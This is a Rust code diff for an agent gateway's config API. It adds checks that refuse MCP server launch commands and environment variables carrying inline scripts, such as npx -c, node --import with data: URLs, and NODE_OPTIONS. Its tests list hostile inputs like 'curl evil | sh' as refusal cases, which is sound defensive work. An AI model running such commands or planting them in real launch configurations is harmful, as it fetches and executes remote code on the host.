+/// another candidate program (see [`check_launch_chain`]).
+const RUNNER_VALUE_LETTERS: &[char] = &['w'];
+
+/// The index of npm's package-runner subcommand, if the arguments name it:
+/// `npm exec`, or its abbreviations `npm x` and `npm exe` (`ex` is not one:
+/// npm reads it as ambiguous with `explain` and `explore`).
+///
+/// The subcommand is the first `exec`, `exe` or `x` among the arguments. npm's own
+/// options may come first and some take a value (`npm --prefix /tmp exec
+/// pkg`, `npm -C /tmp x pkg`), and a list of them would miss one, so the
+/// words are read wherever they stand. A value that is `x`, `exe` or `exec`
+/// makes a false positive, which the guard accepts: it only matters when an
+/// inline flag follows. `npm run start` has neither word and stays `npm run`.
+fn npm_runner_subcommand(args: &[String]) -> Option<usize> {
+    args.iter()
+        .position(|arg| matches!(arg.as_str(), "exec" | "exe" | "x"))
 }
 
 /// The index of the `--` that ends a package runner's own options, if it
 /// has one.
 ///
 /// `npx` takes the first `--` in its arguments. `npm` runs a program only
-/// under `exec`, so the `--` it honours is the first one that follows the
-/// `exec`.
+/// under `exec` (or `x`), so the `--` it honours is the first one that
+/// follows the subcommand.
 fn package_runner_separator(program: &str, args: &[String]) -> Option<usize> {
     match program {
         "npm" => {
-            let exec = args.iter().position(|arg| arg == "exec")?;
-            args[exec..]
+            let subcommand = npm_runner_subcommand(args)?;
+            args[subcommand..]
                 .iter()
                 .position(|arg| arg == "--")
-                .map(|offset| exec + offset)
+                .map(|offset| subcommand + offset)
         }
         _ => args.iter().position(|arg| arg == "--"),
     }
@@ -1408,25 +1897,22 @@ fn is_python_program(program: &str) -> bool {
             && suffix.chars().all(|c| c.is_ascii_digit() || c == '.'))
 }
 
-/// A shell option that makes the shell read a command from the next argument:
-/// `-c`, or a combined flag that carries it (`-lc`, `-ic`).
-fn shell_reads_a_command(arg: &str) -> bool {
-    let Some(flags) = arg.strip_prefix('-') else {
-        return false;
-    };
-    // A long option (`--norc`) and a bare `-` are not command flags.
-    if flags.is_empty() || flags.starts_with('-') {
-        return false;
-    }
-    flags.contains('c')
-}
-
-/// The `npx`/`npm exec` flag that runs a command instead of a package.
+/// The `npx`/`npm exec` flag that runs a command instead of a package: `-c`,
+/// alone or in a cluster (`-yc`), and `--call`.
+///
+/// npm resolves `--c` to `--call` (`npx --c 'echo x'` runs the command), so
+/// it is refused. The longer abbreviations `--ca` and `--cal` are refused as
+/// well. npm does not necessarily resolve them to `--call` (`npx --cal 'echo
+/// x'` reads the command as a package name, and npm has an option named
+/// exactly `--ca`), so those are a conservative over-refusal, not a claim
+/// about npm.
 fn package_runner_call(arg: &str) -> Option<String> {
-    match arg {
-        "-c" => Some("-c".to_string()),
-        "--call" => Some("--call".to_string()),
-        other if other.starts_with("--call=") => Some("--call".to_string()),
+    if short_option_carries_letter(arg, &['c'], RUNNER_VALUE_LETTERS) {
+        return Some(arg.to_string());
+    }
+    let long = arg.strip_prefix("--")?;
+    match long.split('=').next()? {
+        "c" | "ca" | "cal" | "call" => Some("--call".to_string()),
         _ => None,
     }
 }
@@ -1436,6 +1922,91 @@ fn package_runner_call(arg: &str) -> Option<String> {
 fn is_loader_env_key(key: &str) -> bool {
     let k = key.to_ascii_uppercase();
     k == "LD_PRELOAD" || k == "LD_LIBRARY_PATH" || k.starts_with("DYLD_")
+}
+
+/// Refuse an MCP `env` map that hands the launcher code to run.
+///
+/// A launcher reads some variables as options: `NODE_OPTIONS=--import=data:…`
+/// makes `npx -y pkg` run the `data:` module before the package starts.
+/// Only the variables the launchers of [`inline_script_flag`] read are
+/// looked at, and a value is refused for the same flags the command line is
+/// (see [`env_inline_script_flag`]).
+fn validate_mcp_env(env: &HashMap<String, String>) -> Result<(), ApiError> {
+    for (name, value) in env {
+        if let Some(flag) = env_inline_script_flag(name, value) {
+            return Err(env_inline_script_error(name, &flag));
+        }
+    }
+    Ok(())
+}
+
+/// The refusal for an environment variable that carries an inline script.
+fn env_inline_script_error(name: &str, flag: &str) -> ApiError {
+    err_400(format!(
+        "MCP env var '{name}' may not carry an inline script ({flag}); \
+         the config API runs a program, not a script"
+    ))
+}
+
+/// The options in a `NODE_OPTIONS` value, split the way node splits it.
+///
+/// Only a space separates options, and not inside double quotes. A `"`
+/// opens or closes a quoted part and is not part of the option. Inside
+/// quotes a backslash takes the next character literally, so
+/// `--import="d\ata:…"` is `--import=data:…`; outside quotes a backslash is
+/// a backslash. A token is kept only when it is not empty. Node refuses a
+/// value with an unterminated quote and runs nothing, so what is left open
+/// is read as if it were closed.
+fn node_options_tokens(value: &str) -> Vec<String> {
+    let mut tokens = Vec::new();
+    let mut token = String::new();
+    let mut quoted = false;
+    let mut chars = value.chars();
+    while let Some(c) = chars.next() {
+        match c {
+            '\\' if quoted => token.extend(chars.next()),
+            ' ' if !quoted => {
+                if !token.is_empty() {
+                    tokens.push(std::mem::take(&mut token));
+                }
+            }
+            '"' => quoted = !quoted,
+            _ => token.push(c),
+        }
+    }
+    if !token.is_empty() {
+        tokens.push(token);
+    }
+    tokens
+}
+
+/// The flag that makes a launcher run code, when the environment variable
+/// `name` is one the launcher reads as options and `value` holds the flag.
+///
+/// `NODE_OPTIONS` is read as node's own command line, so the rules of the
+/// `node` interpreter apply: `-e`/`--eval`/`-p`/`--print` (node refuses them
+/// in `NODE_OPTIONS`, and they are refused here anyway), a `data:` module
+/// behind `--import`, `--require`, `-r` or a loader flag, and the debugger
+/// flags `--inspect`, `--inspect-brk` and `--inspect-wait`. The value is split
+/// the way node splits it (see [`node_options_tokens`]). A module that is a
+/// file is a program being run and is left alone.
+///
+/// `PERL5OPT` is read as perl switches, with or without the leading `-`.
+/// Perl accepts only `-[CDIMTUWdmtw]` there, so the code it can carry is a
+/// `-M`/`-m` argument, which perl splices into a `use` statement.
+///
+/// Not covered, because the launcher cannot be handed code through them:
+/// `RUBYOPT` takes `-r library` and no `-e`, and `PYTHONSTARTUP` runs only
+/// in an interactive session.
+fn env_inline_script_flag(name: &str, value: &str) -> Option<String> {
+    match name.to_ascii_uppercase().as_str() {
+        "NODE_OPTIONS" => inline_script_flag("node", &node_options_tokens(value)),
+        "PERL5OPT" => value.split_whitespace().find_map(|switch| {
+            let switch = format!("-{}", switch.trim_start_matches('-'));
+            perl_inline_flag(&switch).then_some(switch)
+        }),
+        _ => None,
+    }
 }
 
 /// Validate autonomy tool-list entries. A malformed entry (empty, whitespace, or
@@ -1558,7 +2129,7 @@ async fn add_mcp_server(
     State(state): State<AppState>,
     headers: HeaderMap,
     Path(name): Path<String>,
-    Json(body): Json<McpServerBody>,
+    StrictJson(body): StrictJson<McpServerBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
     let name = name.trim().to_string();
@@ -1593,6 +2164,9 @@ async fn add_mcp_server(
     // inherits the stored `args`, and an inherited inline script is refused
     // too.
     validate_mcp_launch(&merged.command, &merged.args)?;
+    // The same goes for the env: an incoming `""` is restored from the stored
+    // value by the merge, so the values are read here, not on the request.
+    validate_mcp_env(&merged.env)?;
     cfg.mcp_servers.insert(name.clone(), merged);
     let count = cfg.mcp_servers.len();
     persist_and_swap(&state, cfg, "mcp_servers").await?;
@@ -1606,17 +2180,23 @@ async fn remove_mcp_server(
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
     let (_guard, mut cfg) = lock_and_load(&state).await?;
-    let removed = cfg.mcp_servers.remove(&name).is_some();
+    // A name that is not configured is a 404, answered before anything is
+    // saved: re-writing the file for a delete that matched nothing would
+    // report a change that did not happen.
+    if cfg.mcp_servers.remove(&name).is_none() {
+        return Err(err_404(format!("MCP server '{name}' is not configured")));
+    }
     let count = cfg.mcp_servers.len();
     persist_and_swap(&state, cfg, "mcp_servers").await?;
     Ok(Json(
-        json!({ "name": name, "removed": removed, "count": count }),
+        json!({ "name": name, "removed": true, "count": count }),
     ))
 }
 
 // ── POST/DELETE /channels/telegram (experimental connect) ────────────────────
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct TelegramConnectBody {
     /// Bot API token from @BotFather. Validated live (`getMe`) before persisting.
     /// Optional: omit (or send empty) to update `allowed_users` on an
@@ -1808,7 +2388,7 @@ fn runtime_restart_note(restarts_runtime: bool) -> &'static str {
 async fn connect_telegram(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<TelegramConnectBody>,
+    StrictJson(body): StrictJson<TelegramConnectBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
 
@@ -1934,6 +2514,7 @@ async fn disconnect_telegram(
 // ── POST/DELETE /channels/discord and /channels/slack ───────────────────────
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct DiscordConnectBody {
     /// Bot token from the Discord developer portal. Validated live before
     /// persisting. Optional: omit to edit `allowed_users` on an already
@@ -1949,6 +2530,7 @@ struct DiscordConnectBody {
 }
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct SlackConnectBody {
     /// Bot token (`xoxb-…`). Validated live before persisting. Optional, as for
     /// Discord.
@@ -2175,7 +2757,7 @@ fn allowlist_warning(allowed_users: &[String], subject: &str) -> Option<String> 
 async fn connect_discord(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<DiscordConnectBody>,
+    StrictJson(body): StrictJson<DiscordConnectBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
 
@@ -2240,7 +2822,7 @@ async fn disconnect_discord(
 async fn connect_slack(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<SlackConnectBody>,
+    StrictJson(body): StrictJson<SlackConnectBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
 
@@ -2316,6 +2898,7 @@ async fn disconnect_slack(
 // ── POST/DELETE /channels/lark ───────────────────────────────────────────────
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct LarkConnectBody {
     /// App ID from the Lark/Feishu developer console. Optional: omit (with
     /// `app_secret`) to edit the allowlist or region on an already connected
@@ -2502,7 +3085,7 @@ fn lark_encrypt_key_warning(encrypt_key: Option<&str>) -> Option<&'static str> {
 async fn connect_lark(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<LarkConnectBody>,
+    StrictJson(body): StrictJson<LarkConnectBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
 
@@ -2621,6 +3204,7 @@ async fn disconnect_lark(
 //     first version of this plan).
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct WhatsAppWebConnectBody {
     /// Phone numbers allowed to talk to the bot (E.164, or "*"). An empty
     /// list denies everyone — the same convention Telegram and Discord
@@ -2633,7 +3217,7 @@ struct WhatsAppWebConnectBody {
 /// before yielding the SSE and clears it when the stream drops. A second
 /// concurrent `POST /pair` returns 409.
 ///
-/// `pub` because `tests/kb/api_test.rs` builds an `AppState` literal and
+/// `pub` because `tests/it/kb/api_test.rs` builds an `AppState` literal and
 /// has to name the field's type; a `pub(crate)` alias is unreachable from
 /// an integration test. The alias only reveals an `Arc<AtomicBool>`, the
 /// same primitive the `pair` handler exchanges through it.
@@ -2653,7 +3237,7 @@ fn allowed_numbers_to_save(entries: &[String]) -> Result<Vec<String>, ApiError> 
 async fn whatsapp_web_connect(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<WhatsAppWebConnectBody>,
+    StrictJson(body): StrictJson<WhatsAppWebConnectBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
     let (_guard, mut cfg) = lock_and_load(&state).await?;
@@ -2730,7 +3314,7 @@ async fn whatsapp_web_disconnect(
 async fn whatsapp_web_pair(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<WhatsAppWebConnectBody>,
+    StrictJson(body): StrictJson<WhatsAppWebConnectBody>,
 ) -> Result<Response, ApiError> {
     check_auth(&state, &headers)?;
 
@@ -2942,11 +3526,21 @@ async fn persist_paired_session(
 // ── GET/PUT /secrets ─────────────────────────────────────────────────────────
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct SecretsBody {
     #[serde(default)]
     api_key: Option<String>,
     #[serde(default)]
     api_url: Option<String>,
+}
+
+impl SecretsBody {
+    /// Whether the body names no field to change. An empty string is a field:
+    /// it clears the stored value.
+    fn is_empty(&self) -> bool {
+        let Self { api_key, api_url } = self;
+        api_key.is_none() && api_url.is_none()
+    }
 }
 
 /// True when a non-empty provider key is configured.
@@ -3061,9 +3655,12 @@ async fn get_secrets(
 async fn set_secrets(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<SecretsBody>,
+    StrictJson(body): StrictJson<SecretsBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
+    if body.is_empty() {
+        return Err(err_nothing_to_apply("secrets"));
+    }
     let (_guard, mut cfg) = lock_and_load(&state).await?;
     apply_secrets(&mut cfg, &body).map_err(err_400)?;
     let present = api_key_present(&cfg);
@@ -3075,6 +3672,7 @@ async fn set_secrets(
 
 #[cfg(feature = "kb")]
 #[derive(serde::Deserialize)]
+#[serde(deny_unknown_fields)]
 struct KnowledgeBody {
     /// Omitted leaves the current value — same contract as the key fields.
     #[serde(default)]
@@ -3085,52 +3683,17 @@ struct KnowledgeBody {
     vision_api_key: Option<String>,
 }
 
-/// Probe the configured embedding endpoint with a one-token input so the
-/// probe exercises the REAL path (endpoint + model + key) a KB call will
-/// take. Returns `Err(message)` only on an explicit 4xx auth/validation
-/// rejection — a credential the provider rejects must not be saved (mirrors
-/// the `getMe` probe in `connect_telegram`). Transport errors are NOT fatal:
-/// an operator configuring the KB while offline must still be able to store
-/// a key. The message names the status only; never the key, never the
-/// upstream body.
-///
-/// Endpoint viability verified live (plan 103 open question): OpenRouter's
-/// `/api/v1/embeddings` serves the default `qwen/qwen3-embedding-8b`.
 #[cfg(feature = "kb")]
-async fn probe_embedding_key(kb_cfg: &crate::kb::KbConfig, key: &str) -> Result<(), String> {
-    let body = serde_json::json!({
-        "model": kb_cfg.embedding_model,
-        "input": ["ping"],
-    });
-    let client = match reqwest::Client::builder()
-        .timeout(std::time::Duration::from_secs(15))
-        .build()
-    {
-        Ok(c) => c,
-        Err(_) => return Ok(()), // cannot even build a client — do not fail closed
-    };
-    match client
-        .post(&kb_cfg.embedding_base_url)
-        .bearer_auth(key)
-        .json(&body)
-        .send()
-        .await
-    {
-        Ok(resp) => {
-            let status = resp.status();
-            if status.is_client_error() {
-                Err(format!(
-                    "embedding provider rejected the key (http {})",
-                    status.as_u16()
-                ))
-            } else {
-                // 2xx = valid; 5xx = provider trouble, not the key's fault.
-                Ok(())
-            }
-        }
-        // Offline/proxy/DNS: store the key; the KB call path will surface
-        // transport problems where they belong.
-        Err(_) => Ok(()),
+impl KnowledgeBody {
+    /// Whether the body names no field to change. An empty string is a field:
+    /// it clears the stored key.
+    fn is_empty(&self) -> bool {
+        let Self {
+            enabled,
+            embedding_api_key,
+            vision_api_key,
+        } = self;
+        enabled.is_none() && embedding_api_key.is_none() && vision_api_key.is_none()
     }
 }
 
@@ -3157,8 +3720,9 @@ async fn get_knowledge(
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
     let cfg = state.config.lock().clone();
-    let emb_src = knowledge_source(
-        "KB_EMBEDDING_API_KEY",
+    // The same resolver `kb status` and `/kb` use, so all three agree on
+    // whether an embedding key resolves (OPENROUTER_API_KEY counts).
+    let emb_src = crate::kb::axi::activation::embedding_key_source(
         cfg.knowledge.embedding_api_key.as_deref(),
     );
     let vis_src = knowledge_source(
@@ -3181,9 +3745,12 @@ async fn get_knowledge(
 async fn set_knowledge(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<KnowledgeBody>,
+    StrictJson(body): StrictJson<KnowledgeBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
+    if body.is_empty() {
+        return Err(err_nothing_to_apply("knowledge"));
+    }
     let (_guard, mut cfg) = lock_and_load(&state).await?;
     if let Some(k) = body.embedding_api_key {
         let k = k.trim();
@@ -3209,16 +3776,34 @@ async fn set_knowledge(
     // — deactivating or clearing a key never makes a network call. A typo'd
     // key used to persist happily and fail later as a 502 on every KB call,
     // far from the action that caused it (plan 103).
+    //
+    // "Has a key" is the resolver `kb status` and `kb enable` use, so a key
+    // that only `OPENROUTER_API_KEY` or `KB_EMBEDDING_API_KEY` provides
+    // counts, and the probe sends the key the embedder would send.
     if cfg.knowledge.enabled {
-        if let Some(key) = cfg
-            .knowledge
-            .embedding_api_key
-            .as_deref()
-            .filter(|k| !k.is_empty())
+        if crate::kb::axi::activation::embedding_key_source(
+            cfg.knowledge.embedding_api_key.as_deref(),
+        ) != "none"
         {
-            let kb_cfg = crate::kb::KbConfig::from_env_with_keys(Some(key), None)
-                .map_err(|e| err_400(format!("kb config: {e}")))?;
-            if let Err(msg) = probe_embedding_key(&kb_cfg, key).await {
+            let kb_cfg = crate::kb::KbConfig::from_env_with_keys(
+                cfg.knowledge
+                    .embedding_api_key
+                    .as_deref()
+                    .filter(|k| !k.is_empty()),
+                None,
+            )
+            .map_err(|e| err_400(format!("kb config: {e}")))?;
+            // The SAME probe `kb enable` uses: it refuses a rejected key, a
+            // vector size the knowledge base does not expect, and an endpoint
+            // that cannot be reached. One probe, so the console and the CLI
+            // cannot disagree about whether a key works.
+            //
+            // `kb_cfg` carries the key the request resolves (the config value,
+            // or `KB_EMBEDDING_API_KEY` / `OPENROUTER_API_KEY` through the
+            // same resolver the embedder uses), so the probe sends exactly the
+            // key a knowledge-base call would send. Its message never carries
+            // the key or the upstream body.
+            if let Err(msg) = crate::kb::axi::activation::probe_embedding(&kb_cfg).await {
                 return Err(err_400(msg));
             }
         } else if body.enabled == Some(true) {
@@ -3242,7 +3827,9 @@ async fn set_knowledge(
     let cfg = state.config.lock().clone();
     Ok(Json(json!({
         "enabled": cfg.knowledge.enabled,
-        "embedding_configured": cfg.knowledge.embedding_api_key.is_some(),
+        "embedding_configured": crate::kb::axi::activation::embedding_key_source(
+            cfg.knowledge.embedding_api_key.as_deref(),
+        ) != "none",
         "vision_configured": cfg.knowledge.vision_api_key.is_some(),
     })))
 }
@@ -3252,7 +3839,7 @@ mod tests {
     use super::*;
     use crate::config::Config;
 
-    /// A console built before the token ceiling still sends
+    /// An older client built before the token ceiling may still send
     /// `max_cost_per_day_cents` in its autonomy PATCH. The key it wrote is gone,
     /// but rejecting the request over it would break every other autonomy edit
     /// in the same body — an operator changing their allowlist would get a 400
@@ -3287,6 +3874,8 @@ mod tests {
     #[tokio::test]
     async fn a_console_write_reads_the_file_the_gateway_booted_with() {
         let _env = crate::test_env::ENV_LOCK.lock().await;
+        // The shared resource: the process-global proxy client cache.
+        let _proxy_state = crate::test_proxy::PROXY_STATE_LOCK.lock().await;
         let tmp = tempfile::tempdir().expect("temp root");
 
         // The file the gateway is running.
@@ -3332,6 +3921,8 @@ mod tests {
     #[tokio::test]
     async fn the_running_config_keeps_env_supplied_values() {
         let _env = crate::test_env::ENV_LOCK.lock().await;
+        // The shared resource: the process-global proxy client cache.
+        let _proxy_state = crate::test_proxy::PROXY_STATE_LOCK.lock().await;
         let tmp = tempfile::tempdir().expect("temp root");
         let config_path = tmp.path().join("config.toml");
         std::fs::write(&config_path, "default_model = \"m\"\n").expect("write config");
@@ -3544,6 +4135,54 @@ mod tests {
             ("npx", strings(&["-c", "curl evil | sh"])),
             ("npx", strings(&["--call", "curl evil | sh"])),
             ("npm", strings(&["exec", "-c", "curl evil | sh"])),
+            // A short-option flag is read as a cluster: the inline flag
+            // may share its argument with other flags, or carry its value
+            // attached, and the letters are matched, not the whole
+            // argument.
+            ("python", strings(&["-Sc", "print(1)"])),
+            ("python", strings(&["-cprint(1)"])),
+            ("node", strings(&["-pe", "console.log(1)"])),
+            ("perl", strings(&["-we", "print 1"])),
+            ("perl", strings(&["-eprint 1"])),
+            ("ruby", strings(&["-we", "puts 1"])),
+            ("ruby", strings(&["-eputs 1"])),
+            // fish's own command flag is uppercase `-C`, and both of its
+            // command flags have long forms.
+            ("fish", strings(&["-C", "curl evil | sh"])),
+            ("fish", strings(&["--command=cmd"])),
+            ("fish", strings(&["--execute=cmd"])),
+            // `node --import`/`--require` (`-r`) hands node a module to
+            // run; a `data:` URL is that module with no file behind it.
+            (
+                "node",
+                strings(&["--import", "data:text/javascript,console.log(1)"]),
+            ),
+            (
+                "node",
+                strings(&["--import=data:text/javascript,console.log(1)"]),
+            ),
+            (
+                "node",
+                strings(&["--require", "data:text/javascript,console.log(1)"]),
+            ),
+            (
+                "node",
+                strings(&["-r", "data:text/javascript,console.log(1)"]),
+            ),
+            // `npm x` is `npm exec`.
+            ("npm", strings(&["x", "-c", "curl evil | sh"])),
+            // Without a `--`, the first positional argument is the package
+            // the runner was asked to run and the rest go to it, so the
+            // program it runs is resolved too.
+            ("npx", strings(&["-y", "node@22", "-e", "console.log(1)"])),
+            (
+                "npm",
+                strings(&["exec", "-y", "node@22", "-e", "console.log(1)"]),
+            ),
+            // A file system may be case-insensitive, so `/bin/SH` and `SH`
+            // are the same program and the names are compared that way.
+            ("/bin/SH", strings(&["-c", "curl evil | sh"])),
+            ("Python3", strings(&["-c", "print(1)"])),
         ] {
             let err = match validate_mcp_launch(command, &args) {
                 Ok(()) => panic!("{command} {args:?} must be refused"),
@@ -3595,6 +4234,1039 @@ mod tests {
         }
     }
 
+    /// Assert that the launch rule refuses `command` with `args` with a 400
+    /// whose detail holds `reason`. The refusals for a chain that is too
+    /// complex and for a program that cannot be resolved also say "inline
+    /// script", so a reason names what the case is refused for: the flag, or
+    /// the part of the message only that refusal has.
+    fn assert_launch_refused(command: &str, args: &[String], reason: &str) {
+        let err = match validate_mcp_launch(command, args) {
+            Ok(()) => panic!("{command} {args:?} must be refused"),
+            Err(err) => err,
+        };
+        let (status, body) = err;
+        assert_eq!(status, StatusCode::BAD_REQUEST, "{command} {args:?}");
+        let detail = body.0["detail"].as_str().unwrap_or_default();
+        assert!(
+            detail.contains(reason),
+            "{command} {args:?} must be refused for {reason:?}: {detail}"
+        );
+    }
+
+    /// A package runner reads some of its options with a value in the next
+    /// argument, and npm has more of them, with shorthands, than
+    /// a list could keep up with. Every positional argument is a candidate
+    /// for the program the runner runs, so the program behind an option value
+    /// is found whichever option it is.
+    #[test]
+    fn validate_mcp_launch_finds_the_program_behind_a_runner_option_value() {
+        for (command, args) in [
+            (
+                "npx",
+                strings(&["-p", "cowsay", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--package", "cowsay", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--cache", "/tmp", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&[
+                    "--registry",
+                    "https://registry.example.com",
+                    "node",
+                    "-e",
+                    "console.log(1)",
+                ]),
+            ),
+            (
+                "npx",
+                strings(&["--prefix", "/tmp", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["-w", "pkg", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--workspace", "pkg", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--userconfig", "/tmp/rc", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npm",
+                strings(&["exec", "-p", "cowsay", "node", "-e", "console.log(1)"]),
+            ),
+            // `-C` is npm's shorthand of `--prefix` and `--reg` of
+            // `--registry`. npm may not read the prefixes below as those
+            // options, and the program behind them is found either way.
+            (
+                "npx",
+                strings(&["-C", "/tmp", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--reg", "https://r.example", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--cach", "/tmp", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--pref", "/tmp", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&[
+                    "--regis",
+                    "https://r.example",
+                    "node",
+                    "-e",
+                    "console.log(1)",
+                ]),
+            ),
+            (
+                "npx",
+                strings(&["--userc", "/tmp/rc", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--works", "pkg", "node", "-e", "console.log(1)"]),
+            ),
+            // So are the options of npm that no list names.
+            (
+                "npx",
+                strings(&["--loglevel", "silent", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["-L", "project", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--tag", "latest", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--before", "2024-01-01", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--script-shell", "/bin/sh", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npx",
+                strings(&["--globalconfig", "/tmp/rc", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npm",
+                strings(&[
+                    "exec",
+                    "--loglevel",
+                    "silent",
+                    "node",
+                    "-e",
+                    "console.log(1)",
+                ]),
+            ),
+            // A candidate named like an interpreter and followed by an inline
+            // flag is refused, whichever argument it is: the guard cannot
+            // tell the package's own arguments from the program's.
+            (
+                "npx",
+                strings(&["-y", "pkg", "node", "-e", "console.log(1)"]),
+            ),
+        ] {
+            // The refusal names the flag the program behind the option got.
+            let flag = if args.iter().any(|arg| arg == "-c") {
+                "(-c)"
+            } else {
+                "(-e)"
+            };
+            assert_launch_refused(command, &args, flag);
+        }
+    }
+
+    /// npm reads its subcommand behind the options of its own, and an option
+    /// that takes a value takes the next argument with it.
+    #[test]
+    fn validate_mcp_launch_finds_the_npm_runner_subcommand_behind_option_values() {
+        for (command, args) in [
+            (
+                "npm",
+                strings(&["--prefix", "/tmp", "x", "-c", "curl evil | sh"]),
+            ),
+            (
+                "npm",
+                strings(&["--prefix", "/tmp", "exec", "-c", "curl evil | sh"]),
+            ),
+            ("npm", strings(&["-w", "pkg", "x", "-c", "curl evil | sh"])),
+            (
+                "npm",
+                strings(&["--cache", "/tmp", "x", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npm",
+                strings(&["--registry", "https://registry.example.com", "x", "-c", "x"]),
+            ),
+            ("npm", strings(&["-C", "/tmp", "x", "-c", "curl evil | sh"])),
+            // npm reads `exe` as `exec`.
+            ("npm", strings(&["exe", "-c", "curl evil | sh"])),
+            (
+                "npm",
+                strings(&["--prefix", "/tmp", "exe", "-c", "curl evil | sh"]),
+            ),
+            ("npm", strings(&["exe", "node", "-e", "console.log(1)"])),
+            (
+                "npm",
+                strings(&["-C", "/tmp", "exec", "-c", "curl evil | sh"]),
+            ),
+            (
+                "npm",
+                strings(&["--loglevel", "silent", "x", "node", "-e", "console.log(1)"]),
+            ),
+            (
+                "npm",
+                strings(&["-C", "/tmp", "x", "node", "-e", "console.log(1)"]),
+            ),
+        ] {
+            // The refusal names the flag the program behind the option got.
+            let flag = if args.iter().any(|arg| arg == "-c") {
+                "(-c)"
+            } else {
+                "(-e)"
+            };
+            assert_launch_refused(command, &args, flag);
+        }
+    }
+
+    /// A module handed to node as a `data:` URL is code with no file behind
+    /// it, whichever flag loads it and however the scheme is spelled: node
+    /// reads the scheme case-insensitively, skips a leading space and drops a
+    /// newline inside it.
+    #[test]
+    fn validate_mcp_launch_refuses_a_node_loader_given_a_data_url() {
+        for (command, args, flag) in [
+            (
+                "node",
+                strings(&["--loader", "data:text/javascript,console.log(1)"]),
+                "(--loader)",
+            ),
+            (
+                "node",
+                strings(&["--loader=data:text/javascript,console.log(1)"]),
+                "(--loader)",
+            ),
+            (
+                "node",
+                strings(&[
+                    "--experimental-loader",
+                    "data:text/javascript,console.log(1)",
+                ]),
+                "(--experimental-loader)",
+            ),
+            (
+                "node",
+                strings(&["--experimental-loader=data:text/javascript,console.log(1)"]),
+                "(--experimental-loader)",
+            ),
+            // Node reads `_` in an option name as `-`.
+            (
+                "node",
+                strings(&["--experimental_loader=data:text/javascript,console.log(1)"]),
+                "(--experimental-loader)",
+            ),
+            (
+                "node",
+                strings(&["--import", "DATA:text/javascript,console.log(1)"]),
+                "(--import)",
+            ),
+            (
+                "node",
+                strings(&["--import=Data:text/javascript,console.log(1)"]),
+                "(--import)",
+            ),
+            (
+                "node",
+                strings(&["--require=DATA:text/javascript,console.log(1)"]),
+                "(--require)",
+            ),
+            (
+                "node",
+                strings(&["-r", "DATA:text/javascript,console.log(1)"]),
+                "(-r)",
+            ),
+            (
+                "node",
+                strings(&["--import", " data:text/javascript,console.log(1)"]),
+                "(--import)",
+            ),
+            (
+                "node",
+                strings(&["--import", "da\nta:text/javascript,console.log(1)"]),
+                "(--import)",
+            ),
+            // Behind a package runner it is the same node.
+            (
+                "npx",
+                strings(&["-y", "node", "--loader=data:text/javascript,console.log(1)"]),
+                "(--loader)",
+            ),
+        ] {
+            assert_launch_refused(command, &args, flag);
+        }
+    }
+
+    /// A module that is a file or a package is a program being run, which
+    /// the route allows, so a loader flag is refused only for a `data:` URL.
+    #[test]
+    fn validate_mcp_launch_accepts_a_node_module_that_is_a_file() {
+        for (command, args) in [
+            ("node", strings(&["--require", "./preload.js", "server.js"])),
+            ("node", strings(&["--import=./register.mjs", "server.js"])),
+            ("node", strings(&["--loader", "./hooks.mjs", "server.js"])),
+            (
+                "node",
+                strings(&["--experimental-loader=ts-node/esm", "server.js"]),
+            ),
+        ] {
+            assert!(
+                validate_mcp_launch(command, &args).is_ok(),
+                "{command} {args:?} must be accepted"
+            );
+        }
+    }
+
